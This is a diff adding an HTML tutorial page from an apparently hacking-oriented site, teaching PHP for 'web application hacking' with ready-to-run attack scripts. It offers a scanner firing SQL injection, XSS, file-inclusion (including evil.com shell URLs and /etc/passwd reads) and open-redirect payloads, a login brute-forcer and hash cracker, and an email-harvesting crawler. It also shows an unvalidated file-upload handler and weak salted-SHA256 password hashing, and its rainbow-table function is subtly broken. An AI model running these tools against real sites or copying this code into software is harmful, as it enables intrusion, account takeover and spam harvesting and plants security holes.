@@ -1,0 +1,1041 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PHP Programming - ZERO</title>
+    <link rel="stylesheet" href="../../../css/style.css">
+    <link rel="stylesheet" href="../../../css/emoji.css">
+    <link rel="stylesheet" href="../../../css/comments.css">
+    <link rel="stylesheet" href="../../../css/notifications.css">
+    <link rel="stylesheet" href="../../../css/interactive.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <meta name="description" content="Learn PHP programming for web hacking and security - ZERO">
+</head>
+<body class="dark-mode">
+    <!-- Header -->
+    <header>
+        <div class="logo">
+            <span class="glitch" data-text="ZERO">ZERO</span>
+        </div>
+        <nav>
+            <ul class="main-nav">
+                <li><a href="../../../index.html"><i class="fas fa-home"></i> Home</a></li>
+                <li><a href="../index.html" class="active"><i class="fas fa-code"></i> Programming</a></li>
+                <li><a href="../../tools/index.html"><i class="fas fa-tools"></i> Hacking Tools</a></li>
+                <li><a href="../../security/index.html"><i class="fas fa-shield-alt"></i> Cybersecurity</a></li>
+                <li><a href="../../ai/index.html"><i class="fas fa-brain"></i> AI & ML</a></li>
+                <li><a href="../../tutorials/index.html"><i class="fas fa-book"></i> Tutorials</a></li>
+                <li><a href="../../contact.html"><i class="fas fa-envelope"></i> Contact</a></li>
+            </ul>
+        </nav>
+        <div class="settings">
+            <div class="theme-toggle">
+                <i class="fas fa-sun"></i>
+                <label class="switch">
+                    <input type="checkbox" id="theme-switch" checked>
+                    <span class="slider round"></span>
+                </label>
+                <i class="fas fa-moon"></i>
+            </div>
+            <div class="language-selector">
+                <select id="language-select">
+                    <option value="en">English</option>
+                    <option value="ar">العربية</option>
+                    <option value="iq">العراقية</option>
+                </select>
+            </div>
+        </div>
+    </header>
+
+    <!-- Main Content -->
+    <main class="language-content">
+        <section class="hero">
+            <div class="hero-content">
+                <h1 class="glitch-title" data-text="PHP PROGRAMMING">PHP PROGRAMMING</h1>
+                <p>Master PHP for web application hacking, server-side exploitation, and security testing.</p>
+                <div class="cta-buttons">
+                    <a href="#basics" class="btn primary-btn glow-effect">PHP Basics <i class="fas fa-arrow-down"></i></a>
+                    <a href="#security" class="btn secondary-btn glow-effect">Security Scripts <i class="fas fa-arrow-down"></i></a>
+                </div>
+            </div>
+            <div class="hero-animation">
+                <div class="matrix-rain"></div>
+            </div>
+        </section>
+
+        <section id="basics" class="php-basics">
+            <h2 class="section-title">PHP BASICS</h2>
+            
+            <div class="basics-grid">
+                <div class="basics-card">
+                    <h3><i class="fab fa-php"></i> Setup & Environment</h3>
+                    <div class="code-block">
+                        <pre><code>// Install PHP
+// Ubuntu/Debian: sudo apt install php php-cli
+// CentOS/RHEL: sudo yum install php php-cli
+// Windows: Download from php.net
+
+// Verify installation
+php -v
+php -m  // List modules
+
+// Run PHP script
+php script.php
+
+// Start built-in server
+php -S localhost:8000
+
+// Install Composer (PHP package manager)
+curl -sS https://getcomposer.org/installer | php
+sudo mv composer.phar /usr/local/bin/composer
+
+// Install dependencies
+composer install
+
+// Run with specific PHP version
+php7.4 script.php</code></pre>
+                    </div>
+                </div>
+
+                <div class="basics-card">
+                    <h3><i class="fas fa-code"></i> Core Syntax</h3>
+                    <div class="code-block">
+                        <pre><code>&lt;?php
+// Variables and data types
+$name = "ZERO";
+$age = 25;
+$skills = ["PHP", "Web Security", "Exploitation"];
+
+// Functions
+function greet($name) {
+    return "Hello, " . $name . "!";
+}
+
+// Classes
+class Hacker {
+    private $name;
+    private $skills;
+    
+    public function __construct($name, $skills) {
+        $this-&gt;name = $name;
+        $this-&gt;skills = $skills;
+    }
+    
+    public function hack() {
+        return $this-&gt;name . " is hacking with: " . implode(", ", $this-&gt;skills);
+    }
+    
+    public function getName() {
+        return $this-&gt;name;
+    }
+}
+
+// Usage
+$skills = ["PHP", "Web Security", "Exploitation"];
+$zero = new Hacker("ZERO", $skills);
+echo $zero-&gt;hack();
+
+// Error handling
+try {
+    $result = 10 / 0;
+} catch (Exception $e) {
+    echo "Error: " . $e-&gt;getMessage();
+}
+
+// File operations
+$content = file_get_contents("file.txt");
+file_put_contents("output.txt", $content);
+
+// Database connection (PDO)
+try {
+    $pdo = new PDO("mysql:host=localhost;dbname=test", "username", "password");
+    $pdo-&gt;setAttribute(PDO::ATTR_ERRMODE, PDO::ERRMODE_EXCEPTION);
+} catch(PDOException $e) {
+    echo "Connection failed: " . $e-&gt;getMessage();
+}
+?&gt;</code></pre>
+                    </div>
+                </div>
+
+                <div class="basics-card">
+                    <h3><i class="fas fa-globe"></i> Web Development</h3>
+                    <div class="code-block">
+                        <pre><code>&lt;?php
+// HTTP requests
+$url = "https://api.example.com/data";
+$ch = curl_init();
+curl_setopt($ch, CURLOPT_URL, $url);
+curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+curl_setopt($ch, CURLOPT_USERAGENT, "ZERO-Hacker/1.0");
+$response = curl_exec($ch);
+curl_close($ch);
+
+// POST request
+$postData = [
+    'username' =&gt; 'admin',
+    'password' =&gt; 'password123'
+];
+
+$ch = curl_init();
+curl_setopt($ch, CURLOPT_URL, "https://target.com/login");
+curl_setopt($ch, CURLOPT_POST, true);
+curl_setopt($ch, CURLOPT_POSTFIELDS, http_build_query($postData));
+curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+$response = curl_exec($ch);
+curl_close($ch);
+
+// Session handling
+session_start();
+$_SESSION['user_id'] = 123;
+$_SESSION['username'] = 'zero';
+
+// Cookie manipulation
+setcookie("session_id", "abc123", time() + 3600, "/");
+$sessionId = $_COOKIE['session_id'] ?? '';
+
+// File upload handling
+if (isset($_FILES['file'])) {
+    $uploadDir = "uploads/";
+    $uploadFile = $uploadDir . basename($_FILES['file']['name']);
+    
+    if (move_uploaded_file($_FILES['file']['tmp_name'], $uploadFile)) {
+        echo "File uploaded successfully";
+    } else {
+        echo "Upload failed";
+    }
+}
+
+// Command execution
+$output = shell_exec("ls -la");
+$output = exec("whoami");
+$output = system("pwd");
+?&gt;</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section id="security" class="security-scripts">
+            <h2 class="section-title">SECURITY SCRIPTS</h2>
+            
+            <div class="scripts-grid">
+                <div class="script-card">
+                    <h3><i class="fas fa-bug"></i> Web Vulnerability Scanner</h3>
+                    <p>Scan websites for common vulnerabilities</p>
+                    <div class="code-block">
+                        <pre><code>&lt;?php
+class WebVulnScanner {
+    private $target;
+    private $results = [];
+    
+    public function __construct($target) {
+        $this-&gt;target = $target;
+    }
+    
+    public function scan() {
+        $this-&gt;scanSQLInjection();
+        $this-&gt;scanXSS();
+        $this-&gt;scanLFI();
+        $this-&gt;scanRFI();
+        $this-&gt;scanOpenRedirect();
+        return $this-&gt;results;
+    }
+    
+    private function scanSQLInjection() {
+        $payloads = [
+            "' OR '1'='1",
+            "' UNION SELECT NULL--",
+            "'; DROP TABLE users--",
+            "admin'--",
+            "1' OR '1'='1'--"
+        ];
+        
+        $endpoints = ["/login.php", "/search.php", "/user.php"];
+        
+        foreach ($endpoints as $endpoint) {
+            foreach ($payloads as $payload) {
+                $url = $this-&gt;target . $endpoint . "?id=" . urlencode($payload);
+                $response = $this-&gt;makeRequest($url);
+                
+                if ($this-&gt;detectSQLError($response)) {
+                    $this-&gt;results[] = [
+                        'type' =&gt; 'SQL Injection',
+                        'url' =&gt; $url,
+                        'payload' =&gt; $payload,
+                        'severity' =&gt; 'High'
+                    ];
+                }
+            }
+        }
+    }
+    
+    private function scanXSS() {
+        $payloads = [
+            "&lt;script&gt;alert('XSS')&lt;/script&gt;",
+            "&lt;img src=x onerror=alert('XSS')&gt;",
+            "javascript:alert('XSS')",
+            "&lt;svg onload=alert('XSS')&gt;&lt;/svg&gt;"
+        ];
+        
+        $endpoints = ["/search.php", "/comment.php", "/profile.php"];
+        
+        foreach ($endpoints as $endpoint) {
+            foreach ($payloads as $payload) {
+                $url = $this-&gt;target . $endpoint . "?q=" . urlencode($payload);
+                $response = $this-&gt;makeRequest($url);
+                
+                if (strpos($response, $payload) !== false) {
+                    $this-&gt;results[] = [
+                        'type' =&gt; 'XSS',
+                        'url' =&gt; $url,
+                        'payload' =&gt; $payload,
+                        'severity' =&gt; 'Medium'
+                    ];
+                }
+            }
+        }
+    }
+    
+    private function scanLFI() {
+        $payloads = [
+            "../../../etc/passwd",
+            "..\\..\\..\\windows\\system32\\drivers\\etc\\hosts",
+            "....//....//....//etc/passwd",
+            "..%2F..%2F..%2Fetc%2Fpasswd"
+        ];
+        
+        $endpoints = ["/include.php", "/file.php", "/page.php"];
+        
+        foreach ($endpoints as $endpoint) {
+            foreach ($payloads as $payload) {
+                $url = $this-&gt;target . $endpoint . "?file=" . urlencode($payload);
+                $response = $this-&gt;makeRequest($url);
+                
+                if (strpos($response, "root:") !== false || strpos($response, "localhost") !== false) {
+                    $this-&gt;results[] = [
+                        'type' =&gt; 'LFI',
+                        'url' =&gt; $url,
+                        'payload' =&gt; $payload,
+                        'severity' =&gt; 'High'
+                    ];
+                }
+            }
+        }
+    }
+    
+    private function scanRFI() {
+        $payloads = [
+            "http://evil.com/shell.txt",
+            "ftp://evil.com/shell.txt",
+            "data://text/plain,&lt;?php system('id'); ?&gt;",
+            "php://filter/convert.base64-encode/resource=index.php"
+        ];
+        
+        $endpoints = ["/include.php", "/file.php"];
+        
+        foreach ($endpoints as $endpoint) {
+            foreach ($payloads as $payload) {
+                $url = $this-&gt;target . $endpoint . "?file=" . urlencode($payload);
+                $response = $this-&gt;makeRequest($url);
+                
+                if (strpos($response, "uid=") !== false || strpos($response, "&lt;?php") !== false) {
+                    $this-&gt;results[] = [
+                        'type' =&gt; 'RFI',
+                        'url' =&gt; $url,
+                        'payload' =&gt; $payload,
+                        'severity' =&gt; 'Critical'
+                    ];
+                }
+            }
+        }
+    }
+    
+    private function scanOpenRedirect() {
+        $payloads = [
+            "https://evil.com",
+            "//evil.com",
+            "javascript:alert('redirect')",
+            "data:text/html,&lt;script&gt;alert('redirect')&lt;/script&gt;"
+        ];
+        
+        $endpoints = ["/redirect.php", "/logout.php", "/login.php"];
+        
+        foreach ($endpoints as $endpoint) {
+            foreach ($payloads as $payload) {
+                $url = $this-&gt;target . $endpoint . "?redirect=" . urlencode($payload);
+                $response = $this-&gt;makeRequest($url);
+                
+                if (strpos($response, "Location: " . $payload) !== false) {
+                    $this-&gt;results[] = [
+                        'type' =&gt; 'Open Redirect',
+                        'url' =&gt; $url,
+                        'payload' =&gt; $payload,
+                        'severity' =&gt; 'Medium'
+                    ];
+                }
+            }
+        }
+    }
+    
+    private function makeRequest($url) {
+        $ch = curl_init();
+        curl_setopt($ch, CURLOPT_URL, $url);
+        curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+        curl_setopt($ch, CURLOPT_FOLLOWLOCATION, false);
+        curl_setopt($ch, CURLOPT_USERAGENT, "ZERO-Scanner/1.0");
+        curl_setopt($ch, CURLOPT_TIMEOUT, 10);
+        $response = curl_exec($ch);
+        curl_close($ch);
+        return $response;
+    }
+    
+    private function detectSQLError($response) {
+        $errors = [
+            "mysql_fetch_array",
+            "ORA-01756",
+            "SQL syntax",
+            "mysql_num_rows",
+            "PostgreSQL",
+            "SQLServer JDBC Driver"
+        ];
+        
+        foreach ($errors as $error) {
+            if (stripos($response, $error) !== false) {
+                return true;
+            }
+        }
+        return false;
+    }
+    
+    public function printResults() {
+        echo "=== VULNERABILITY SCAN RESULTS ===\n";
+        foreach ($this-&gt;results as $result) {
+            echo "[{$result['severity']}] {$result['type']}\n";
+            echo "URL: {$result['url']}\n";
+            echo "Payload: {$result['payload']}\n";
+            echo "---\n";
+        }
+    }
+}
+
+// Usage
+$scanner = new WebVulnScanner("https://vulnerable-site.com");
+$results = $scanner-&gt;scan();
+$scanner-&gt;printResults();
+?&gt;</code></pre>
+                    </div>
+                </div>
+
+                <div class="script-card">
+                    <h3><i class="fas fa-key"></i> Password Cracker</h3>
+                    <p>Hash cracking and brute force tools</p>
+                    <div class="code-block">
+                        <pre><code>&lt;?php
+class PasswordCracker {
+    private $wordlist;
+    private $hashAlgorithms = ['md5', 'sha1', 'sha256', 'sha512'];
+    
+    public function __construct($wordlistFile = null) {
+        if ($wordlistFile && file_exists($wordlistFile)) {
+            $this-&gt;wordlist = file($wordlistFile, FILE_IGNORE_NEW_LINES);
+        } else {
+            $this-&gt;wordlist = [
+                'password', '123456', 'admin', 'root', 'test',
+                'qwerty', 'letmein', 'welcome', 'monkey', 'dragon'
+            ];
+        }
+    }
+    
+    public function crackHash($hash, $algorithm = 'md5') {
+        foreach ($this-&gt;wordlist as $word) {
+            $hashedWord = hash($algorithm, $word);
+            if ($hashedWord === $hash) {
+                return [
+                    'password' =&gt; $word,
+                    'algorithm' =&gt; $algorithm,
+                    'hash' =&gt; $hash
+                ];
+            }
+        }
+        return false;
+    }
+    
+    public function crackMultipleHashes($hashes, $algorithm = 'md5') {
+        $results = [];
+        foreach ($hashes as $hash) {
+            $result = $this-&gt;crackHash($hash, $algorithm);
+            if ($result) {
+                $results[] = $result;
+            }
+        }
+        return $results;
+    }
+    
+    public function generateWordlist($minLength = 4, $maxLength = 8, $chars = 'abcdefghijklmnopqrstuvwxyz0123456789') {
+        $wordlist = [];
+        $this-&gt;generateCombinations($chars, $minLength, $maxLength, '', $wordlist);
+        return $wordlist;
+    }
+    
+    private function generateCombinations($chars, $minLength, $maxLength, $current, &amp;$wordlist) {
+        if (strlen($current) &gt;= $minLength) {
+            $wordlist[] = $current;
+        }
+        
+        if (strlen($current) &lt; $maxLength) {
+            for ($i = 0; $i &lt; strlen($chars); $i++) {
+                $this-&gt;generateCombinations($chars, $minLength, $maxLength, $current . $chars[$i], $wordlist);
+            }
+        }
+    }
+    
+    public function rainbowTable($algorithm = 'md5', $maxLength = 6) {
+        $rainbowTable = [];
+        $chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
+        
+        for ($length = 1; $length &lt;= $maxLength; $length++) {
+            $combinations = $this-&gt;generateCombinations($chars, $length, $length, '', []);
+            foreach ($combinations as $word) {
+                $hash = hash($algorithm, $word);
+                $rainbowTable[$hash] = $word;
+            }
+        }
+        
+        return $rainbowTable;
+    }
+    
+    public function bruteForce($target, $username, $passwordField = 'password', $usernameField = 'username') {
+        $results = [];
+        
+        foreach ($this-&gt;wordlist as $password) {
+            $postData = [
+                $usernameField =&gt; $username,
+                $passwordField =&gt; $password
+            ];
+            
+            $response = $this-&gt;makeLoginRequest($target, $postData);
+            
+            if ($this-&gt;isLoginSuccessful($response)) {
+                $results[] = [
+                    'username' =&gt; $username,
+                    'password' =&gt; $password,
+                    'url' =&gt; $target
+                ];
+                break;
+            }
+        }
+        
+        return $results;
+    }
+    
+    private function makeLoginRequest($url, $postData) {
+        $ch = curl_init();
+        curl_setopt($ch, CURLOPT_URL, $url);
+        curl_setopt($ch, CURLOPT_POST, true);
+        curl_setopt($ch, CURLOPT_POSTFIELDS, http_build_query($postData));
+        curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+        curl_setopt($ch, CURLOPT_FOLLOWLOCATION, true);
+        curl_setopt($ch, CURLOPT_USERAGENT, "ZERO-Cracker/1.0");
+        $response = curl_exec($ch);
+        $httpCode = curl_getinfo($ch, CURLINFO_HTTP_CODE);
+        curl_close($ch);
+        
+        return [
+            'body' =&gt; $response,
+            'code' =&gt; $httpCode
+        ];
+    }
+    
+    private function isLoginSuccessful($response) {
+        // Check for common success indicators
+        $successIndicators = [
+            'welcome',
+            'dashboard',
+            'logout',
+            'profile',
+            'admin'
+        ];
+        
+        $failureIndicators = [
+            'invalid',
+            'incorrect',
+            'failed',
+            'error',
+            'login'
+        ];
+        
+        $body = strtolower($response['body']);
+        
+        foreach ($successIndicators as $indicator) {
+            if (strpos($body, $indicator) !== false) {
+                return true;
+            }
+        }
+        
+        foreach ($failureIndicators as $indicator) {
+            if (strpos($body, $indicator) !== false) {
+                return false;
+            }
+        }
+        
+        // Check HTTP status code
+        return $response['code'] == 200;
+    }
+}
+
+// Usage examples
+$cracker = new PasswordCracker();
+
+// Crack single hash
+$hash = "5f4dcc3b5aa765d61d8327deb882cf99"; // "password" in MD5
+$result = $cracker-&gt;crackHash($hash, 'md5');
+if ($result) {
+    echo "Password found: {$result['password']}\n";
+}
+
+// Generate rainbow table
+$rainbowTable = $cracker-&gt;rainbowTable('md5', 4);
+echo "Rainbow table generated with " . count($rainbowTable) . " entries\n";
+
+// Brute force login
+$results = $cracker-&gt;bruteForce("https://target.com/login.php", "admin");
+foreach ($results as $result) {
+    echo "Login successful: {$result['username']}:{$result['password']}\n";
+}
+?&gt;</code></pre>
+                    </div>
+                </div>
+
+                <div class="script-card">
+                    <h3><i class="fas fa-spider"></i> Web Crawler</h3>
+                    <p>Advanced web crawling and reconnaissance</p>
+                    <div class="code-block">
+                        <pre><code>&lt;?php
+class WebCrawler {
+    private $visitedUrls = [];
+    private $foundEmails = [];
+    private $foundLinks = [];
+    private $maxPages;
+    private $baseUrl;
+    
+    public function __construct($baseUrl, $maxPages = 100) {
+        $this-&gt;baseUrl = $baseUrl;
+        $this-&gt;maxPages = $maxPages;
+    }
+    
+    public function crawl() {
+        $this-&gt;crawlPage($this-&gt;baseUrl);
+        $this-&gt;printResults();
+    }
+    
+    private function crawlPage($url) {
+        if (count($this-&gt;visitedUrls) &gt;= $this-&gt;maxPages || in_array($url, $this-&gt;visitedUrls)) {
+            return;
+        }
+        
+        $this-&gt;visitedUrls[] = $url;
+        echo "Crawling: $url\n";
+        
+        $html = $this-&gt;fetchPage($url);
+        if (!$html) {
+            return;
+        }
+        
+        $this-&gt;extractEmails($html);
+        $links = $this-&gt;extractLinks($html);
+        
+        foreach ($links as $link) {
+            if ($this-&gt;isValidUrl($link) && !in_array($link, $this-&gt;visitedUrls)) {
+                $this-&gt;crawlPage($link);
+            }
+        }
+    }
+    
+    private function fetchPage($url) {
+        $ch = curl_init();
+        curl_setopt($ch, CURLOPT_URL, $url);
+        curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+        curl_setopt($ch, CURLOPT_FOLLOWLOCATION, true);
+        curl_setopt($ch, CURLOPT_USERAGENT, "ZERO-Crawler/1.0");
+        curl_setopt($ch, CURLOPT_TIMEOUT, 10);
+        curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+        
+        $html = curl_exec($ch);
+        $httpCode = curl_getinfo($ch, CURLINFO_HTTP_CODE);
+        curl_close($ch);
+        
+        if ($httpCode == 200) {
+            return $html;
+        }
+        
+        return false;
+    }
+    
+    private function extractEmails($html) {
+        $pattern = '/\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Z|a-z]{2,}\b/';
+        preg_match_all($pattern, $html, $matches);
+        
+        foreach ($matches[0] as $email) {
+            if (!in_array($email, $this-&gt;foundEmails)) {
+                $this-&gt;foundEmails[] = $email;
+            }
+        }
+    }
+    
+    private function extractLinks($html) {
+        $pattern = '/href=[\'"]([^\'"]+)[\'"]/i';
+        preg_match_all($pattern, $html, $matches);
+        
+        $links = [];
+        foreach ($matches[1] as $link) {
+            if (strpos($link, 'http') === 0) {
+                $links[] = $link;
+            } elseif (strpos($link, '/') === 0) {
+                $links[] = $this-&gt;baseUrl . $link;
+            }
+        }
+        
+        return array_unique($links);
+    }
+    
+    private function isValidUrl($url) {
+        $parsedUrl = parse_url($url);
+        $baseParsed = parse_url($this-&gt;baseUrl);
+        
+        return isset($parsedUrl['host']) && 
+               $parsedUrl['host'] === $baseParsed['host'];
+    }
+    
+    private function printResults() {
+        echo "\n=== CRAWLING RESULTS ===\n";
+        echo "Visited URLs: " . count($this-&gt;visitedUrls) . "\n";
+        echo "Found Emails: " . count($this-&gt;foundEmails) . "\n";
+        echo "Found Links: " . count($this-&gt;foundLinks) . "\n";
+        
+        echo "\nEmails found:\n";
+        foreach ($this-&gt;foundEmails as $email) {
+            echo "  $email\n";
+        }
+        
+        echo "\nLinks found:\n";
+        foreach ($this-&gt;foundLinks as $link) {
+            echo "  $link\n";
+        }
+    }
+    
+    public function extractForms($html) {
+        $forms = [];
+        $pattern = '/&lt;form[^&gt;]*&gt;(.*?)&lt;\/form&gt;/is';
+        preg_match_all($pattern, $html, $matches);
+        
+        foreach ($matches[0] as $form) {
+            $formData = [];
+            
+            // Extract action
+            preg_match('/action=[\'"]([^\'"]+)[\'"]/i', $form, $actionMatch);
+            $formData['action'] = $actionMatch[1] ?? '';
+            
+            // Extract method
+            preg_match('/method=[\'"]([^\'"]+)[\'"]/i', $form, $methodMatch);
+            $formData['method'] = $methodMatch[1] ?? 'GET';
+            
+            // Extract inputs
+            $inputPattern = '/&lt;input[^&gt;]*&gt;/i';
+            preg_match_all($inputPattern, $form, $inputMatches);
+            
+            $inputs = [];
+            foreach ($inputMatches[0] as $input) {
+                preg_match('/name=[\'"]([^\'"]+)[\'"]/i', $input, $nameMatch);
+                preg_match('/type=[\'"]([^\'"]+)[\'"]/i', $input, $typeMatch);
+                preg_match('/value=[\'"]([^\'"]+)[\'"]/i', $input, $valueMatch);
+                
+                $inputs[] = [
+                    'name' =&gt; $nameMatch[1] ?? '',
+                    'type' =&gt; $typeMatch[1] ?? 'text',
+                    'value' =&gt; $valueMatch[1] ?? ''
+                ];
+            }
+            
+            $formData['inputs'] = $inputs;
+            $forms[] = $formData;
+        }
+        
+        return $forms;
+    }
+}
+
+// Usage
+$crawler = new WebCrawler("https://example.com", 10);
+$crawler-&gt;crawl();
+?&gt;</code></pre>
+                    </div>
+                </div>
+
+                <div class="script-card">
+                    <h3><i class="fas fa-lock"></i> Encryption Tools</h3>
+                    <p>Cryptographic functions and secure communication</p>
+                    <div class="code-block">
+                        <pre><code>&lt;?php
+class CryptoUtils {
+    
+    // AES Encryption
+    public static function encryptAES($data, $key, $method = 'AES-256-CBC') {
+        $iv = openssl_random_pseudo_bytes(openssl_cipher_iv_length($method));
+        $encrypted = openssl_encrypt($data, $method, $key, 0, $iv);
+        return base64_encode($iv . $encrypted);
+    }
+    
+    public static function decryptAES($encryptedData, $key, $method = 'AES-256-CBC') {
+        $data = base64_decode($encryptedData);
+        $ivLength = openssl_cipher_iv_length($method);
+        $iv = substr($data, 0, $ivLength);
+        $encrypted = substr($data, $ivLength);
+        return openssl_decrypt($encrypted, $method, $key, 0, $iv);
+    }
+    
+    // RSA Key Generation
+    public static function generateRSAKeyPair($bits = 2048) {
+        $config = [
+            "digest_alg" =&gt; "sha512",
+            "private_key_bits" =&gt; $bits,
+            "private_key_type" =&gt; OPENSSL_KEYTYPE_RSA,
+        ];
+        
+        $res = openssl_pkey_new($config);
+        openssl_pkey_export($res, $privateKey);
+        $publicKey = openssl_pkey_get_details($res)['key'];
+        
+        return [
+            'private' =&gt; $privateKey,
+            'public' =&gt; $publicKey
+        ];
+    }
+    
+    // RSA Encryption
+    public static function encryptRSA($data, $publicKey) {
+        openssl_public_encrypt($data, $encrypted, $publicKey);
+        return base64_encode($encrypted);
+    }
+    
+    public static function decryptRSA($encryptedData, $privateKey) {
+        $data = base64_decode($encryptedData);
+        openssl_private_decrypt($data, $decrypted, $privateKey);
+        return $decrypted;
+    }
+    
+    // Password Hashing
+    public static function hashPassword($password, $salt = null) {
+        if ($salt === null) {
+            $salt = bin2hex(random_bytes(16));
+        }
+        
+        $hash = hash('sha256', $password . $salt);
+        return $salt . ':' . $hash;
+    }
+    
+    public static function verifyPassword($password, $hashedPassword) {
+        $parts = explode(':', $hashedPassword);
+        if (count($parts) !== 2) {
+            return false;
+        }
+        
+        $salt = $parts[0];
+        $hash = $parts[1];
+        
+        return hash('sha256', $password . $salt) === $hash;
+    }
+    
+    // XOR Encryption
+    public static function xorEncrypt($data, $key) {
+        $result = '';
+        for ($i = 0; $i &lt; strlen($data); $i++) {
+            $result .= chr(ord($data[$i]) ^ ord($key[$i % strlen($key)]));
+        }
+        return base64_encode($result);
+    }
+    
+    public static function xorDecrypt($encryptedData, $key) {
+        $data = base64_decode($encryptedData);
+        return self::xorEncrypt($data, $key); // XOR is symmetric
+    }
+    
+    // Generate Random Data
+    public static function generateRandomBytes($length = 32) {
+        return bin2hex(random_bytes($length));
+    }
+    
+    public static function generateRandomString($length = 16, $chars = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789') {
+        $result = '';
+        for ($i = 0; $i &lt; $length; $i++) {
+            $result .= $chars[random_int(0, strlen($chars) - 1)];
+        }
+        return $result;
+    }
+    
+    // Hash Functions
+    public static function hashMD5($data) {
+        return md5($data);
+    }
+    
+    public static function hashSHA1($data) {
+        return sha1($data);
+    }
+    
+    public static function hashSHA256($data) {
+        return hash('sha256', $data);
+    }
+    
+    public static function hashSHA512($data) {
+        return hash('sha512', $data);
+    }
+    
+    // HMAC
+    public static function hmac($data, $key, $algorithm = 'sha256') {
+        return hash_hmac($algorithm, $data, $key);
+    }
+    
+    // Base64 Encoding/Decoding
+    public static function base64Encode($data) {
+        return base64_encode($data);
+    }
+    
+    public static function base64Decode($data) {
+        return base64_decode($data);
+    }
+    
+    // URL Safe Base64
+    public static function base64UrlEncode($data) {
+        return str_replace(['+', '/', '='], ['-', '_', ''], base64_encode($data));
+    }
+    
+    public static function base64UrlDecode($data) {
+        $data = str_replace(['-', '_'], ['+', '/'], $data);
+        $remainder = strlen($data) % 4;
+        if ($remainder) {
+            $data .= str_repeat('=', 4 - $remainder);
+        }
+        return base64_decode($data);
+    }
+}
+
+// Usage examples
+$message = "Secret message from ZERO";
+$key = "ZERO_SECRET_KEY_32_CHARS_LONG";
+
+// AES Encryption
+$encrypted = CryptoUtils::encryptAES($message, $key);
+$decrypted = CryptoUtils::decryptAES($encrypted, $key);
+echo "AES Encrypted: $encrypted\n";
+echo "AES Decrypted: $decrypted\n";
+
+// RSA Encryption
+$keyPair = CryptoUtils::generateRSAKeyPair();
+$rsaEncrypted = CryptoUtils::encryptRSA($message, $keyPair['public']);
+$rsaDecrypted = CryptoUtils::decryptRSA($rsaEncrypted, $keyPair['private']);
+echo "RSA Encrypted: $rsaEncrypted\n";
+echo "RSA Decrypted: $rsaDecrypted\n";
+
+// Password Hashing
+$password = "mypassword123";
+$hashed = CryptoUtils::hashPassword($password);
+$isValid = CryptoUtils::verifyPassword($password, $hashed);
+echo "Password Hash: $hashed\n";
+echo "Password Valid: " . ($isValid ? 'Yes' : 'No') . "\n";
+
+// XOR Encryption
+$xorEncrypted = CryptoUtils::xorEncrypt($message, $key);
+$xorDecrypted = CryptoUtils::xorDecrypt($xorEncrypted, $key);
+echo "XOR Encrypted: $xorEncrypted\n";
+echo "XOR Decrypted: $xorDecrypted\n";
+
+// Random Generation
+$randomBytes = CryptoUtils::generateRandomBytes(16);
+$randomString = CryptoUtils::generateRandomString(20);
+echo "Random Bytes: $randomBytes\n";
+echo "Random String: $randomString\n";
+?&gt;</code></pre>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <section class="resources">
+            <h2 class="section-title">LEARNING RESOURCES</h2>
+            
+            <div class="resources-grid">
+                <div class="resource-card">
+                    <h3><i class="fas fa-book"></i> Essential Libraries</h3>
+                    <ul>
+                        <li><strong>Composer</strong> - Dependency management</li>
+                        <li><strong>Guzzle</strong> - HTTP client</li>
+                        <li><strong>Symfony</strong> - Web framework</li>
+                        <li><strong>Laravel</strong> - Full-stack framework</li>
+                        <li><strong>PHPUnit</strong> - Unit testing</li>
+                        <li><strong>Monolog</strong> - Logging</li>
+                        <li><strong>Twig</strong> - Template engine</li>
+                        <li><strong>Doctrine</strong> - ORM</li>
+                    </ul>
+                </div>
+
+                <div class="resource-card">
+                    <h3><i class="fas fa-link"></i> Useful Links</h3>
+                    <ul>
+                        <li><a href="https://www.php.net/docs.php" target="_blank">PHP Documentation</a></li>
+                        <li><a href="https://getcomposer.org/" target="_blank">Composer</a></li>
+                        <li><a href="https://symfony.com/" target="_blank">Symfony Framework</a></li>
+                        <li><a href="https://laravel.com/" target="_blank">Laravel Framework</a></li>
+                        <li><a href="https://owasp.org/www-project-top-ten/" target="_blank">OWASP Top 10</a></li>
+                    </ul>
+                </div>
+            </div>
+        </section>
+    </main>
+
+    <!-- Footer -->
+    <footer>
+        <div class="footer-content">
+            <div class="footer-logo">
+                <span class="glitch" data-text="ZERO">ZERO</span>
+                <p>The ultimate resource for hackers and programmers</p>
+            </div>
+            <div class="footer-links">
+                <div class="footer-column">
+                    <h3>Navigation</h3>
+                    <ul>
+                        <li><a href="../../../index.html">Home</a></li>
+                        <li><a href="../index.html">Programming</a></li>
+                        <li><a href="../../tools/index.html">Hacking Tools</a></li>
+                        <li><a href="../../security/index.html">Cybersecurity</a></li>
+                        <li><a href="../../ai/index.html">AI & ML</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Resources</h3>
+                    <ul>
+                        <li><a href="../../tutorials/index.html">Tutorials</a></li>
+                        <li><a href="../../articles/index.html">Articles</a></li>
+                        <li><a href="../../downloads/index.html">Downloads</a></li>
+                        <li><a href="../../forum/index.html">Community Forum</a></li>
+                    </ul>
+                </div>
+                <div class="footer-column">
+                    <h3>Contact</h3>
+                    <ul>
+                        <li><a href="https://t.me/ZERO_Contact" target="_blank"><i class="fab fa-telegram"></i> Telegram</a></li>
+                        <li><a href="../../contact.html"><i class="fas fa-envelope"></i> Contact Form</a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+        <div class="footer-bottom">
+            <p>&copy; 2025 ZERO. All Rights Reserved. The content on this website is for educational purposes only.</p>
+        </div>
+    </footer>
+
+    <script src="../../../js/script.js"></script>
+    <script src="../../../js/emoji.js"></script>
